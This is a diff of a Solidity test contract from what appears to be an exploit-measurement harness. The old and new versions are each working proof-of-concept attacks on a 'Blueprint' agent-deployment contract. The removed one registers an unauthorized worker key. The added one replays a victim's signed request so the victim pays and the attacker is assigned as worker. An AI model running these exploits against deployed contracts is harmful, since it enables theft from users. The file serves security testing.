@@ -1,61 +1,67 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_467_L04_r1 is ExhibitHarness {
-    function exploit() internal override {
-        address attacker = address(0xBEEF);
-        address victim = address(0xCAFE);
-        bytes memory fakeKey = hex"deadbeef";
-        string memory base64Proposal = "encrypted-proposal";
-        string memory serverURL = "https://example.com";
-        bytes32 victimProjectId = keccak256("victim-private-project");
+    uint256 private constant COST = 100e18;
+    bytes32 private constant PID = bytes32(uint256(0x123456));
+    string private constant PROP = "base64Proposal";
+    string private constant URL = "https://app.crestal.network";
 
-        _victim(victim);
+    function _sign() internal view returns (bytes memory sig, address signer) {
+        uint256 pk = 0xA11CE;
+        signer = vm.addr(pk);
+        bytes32 digest = blueprint.getRequestDeploymentDigest(PID, PROP, URL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
+        sig = abi.encodePacked(r, s, v);
+    }
+
+    function _setupPayment() internal {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
+    }
+
+    function _fundAndApprove(address signer) internal {
+        mockToken.mint(signer, COST * 10);
+        vm.prank(signer);
+        mockToken.approve(address(blueprint), COST);
+    }
+
+    function _attack(address attacker, bytes memory sig) internal returns (bytes32 requestID) {
+        vm.prank(attacker);
+        requestID = blueprint.createAgentWithTokenWithSig(
+            PID, PROP, attacker, URL, address(mockToken), sig
+        );
+    }
+
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
+
+        address attacker = address(0xB0B);
+        (bytes memory sig, address signer) = _sign();
+
+        _measureToken(address(mockToken));
+        _setupPayment();
+        _fundAndApprove(signer);
+
+        _victim(signer);
         _attacker(attacker);
         _protocol(address(blueprint));
-        _measureToken(address(mockToken));
-        _impact("token_decimals", 18);
-        _impact("cond_victim_mistake", 1);
 
-        // Attacker registers a fake worker public key without authorization.
-        vm.prank(attacker);
-        blueprint.setWorkerPublicKey(fakeKey);
+        uint256 victimBefore = mockToken.balanceOf(signer);
+        uint256 feeBefore = mockToken.balanceOf(blueprint.feeCollectionWalletAddress());
 
-        // Harness bypass measurement for the unrestricted registration.
-        vm.prank(attacker);
-        bool ok = _bypass(
-            "unrestrictedSetWorkerPublicKey",
-            address(blueprint),
-            abi.encodeCall(BlueprintCore.setWorkerPublicKey, (fakeKey))
-        );
-        assertTrue(ok, "attacker could not register worker key");
+        bytes32 requestID = _attack(attacker, sig);
 
-        // Verify attacker is in the worker list and key is retrievable.
-        address[] memory workers = blueprint.getWorkerAddresses();
-        bool found;
-        for (uint256 i = 0; i < workers.length; i++) {
-            if (workers[i] == attacker) {
-                found = true;
-                break;
-            }
-        }
-        assertTrue(found, "attacker not in worker list");
-        assertEq(blueprint.getWorkerPublicKey(attacker), fakeKey, "fake key not stored");
-
-        // Victim selects attacker as private worker and creates a private deployment request.
-        vm.prank(victim);
-        bytes32 requestID = blueprint.createProjectIDAndPrivateDeploymentRequest(
-            victimProjectId, base64Proposal, attacker, serverURL
+        assertEq(mockToken.balanceOf(signer), victimBefore - COST, "victim did not lose payment");
+        assertEq(
+            mockToken.balanceOf(blueprint.feeCollectionWalletAddress()),
+            feeBefore + COST,
+            "fee not collected"
         );
 
-        // Attacker is assigned as worker with Pickup status, controlling deployment.
-        (BlueprintCore.Status status, address deployWorkerAddr) = blueprint.requestDeploymentStatus(requestID);
-        assertEq(uint256(status), uint256(BlueprintCore.Status.Pickup), "request not assigned");
-        assertEq(deployWorkerAddr, attacker, "attacker not deploy worker");
-
-        // No ERC20 payment was required on this private deployment path.
-        assertEq(mockToken.balanceOf(victim), 0, "unexpected payment");
+        (, address worker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(worker, attacker, "attacker not assigned as worker");
     }
 }
